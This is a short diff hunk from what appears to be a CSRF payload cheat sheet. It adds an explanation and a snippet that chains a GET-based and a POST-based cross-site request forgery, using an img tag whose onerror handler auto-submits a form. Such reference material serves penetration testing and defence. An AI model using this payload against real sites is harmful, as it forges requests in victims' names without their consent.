@@ -21,6 +21,11 @@
 <input type="submit" value="Submit Request" />
 </form>
 ```
+If you want to chain a GET CSRF and a POST CSRF in the same request you can do something like the following where CSRFGET is replaced with the GET request action you want to do. 
+
+```    <img src="CSRFGET" onerror="document.forms[0].submit()";></img>
+````
+
 
 ## JSON
 
